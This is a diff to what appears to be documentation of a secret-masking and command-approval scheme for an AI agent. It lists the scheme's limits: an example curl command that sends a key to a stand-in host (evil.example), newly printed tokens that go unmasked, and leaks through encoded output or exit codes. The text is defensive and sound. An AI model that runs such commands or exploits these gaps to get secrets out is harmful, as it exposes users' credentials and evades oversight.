@@ -64,6 +64,10 @@ And it is the default. Be clear about what it is:
 - **What an approved command does with its secrets.** `sh -c 'curl
   https://evil.example/?k=$KEY'` sends the key if you approve it, and
   approving `node build.js` approves whatever the agent wrote in `build.js`.
+- **Secrets the command creates or finds.** Only the secrets bound to a
+  command are masked in its output. A new token it creates and prints
+  (`gh auth token`, a login response), or any other secret it reads and
+  prints, reaches the agent.
 - **Leaks through output.** Masking is a safety net for accidents, not a
   defence: it misses transformed values (base32, reversed, compressed and
   more), and a command can signal what it knows through its exit code or
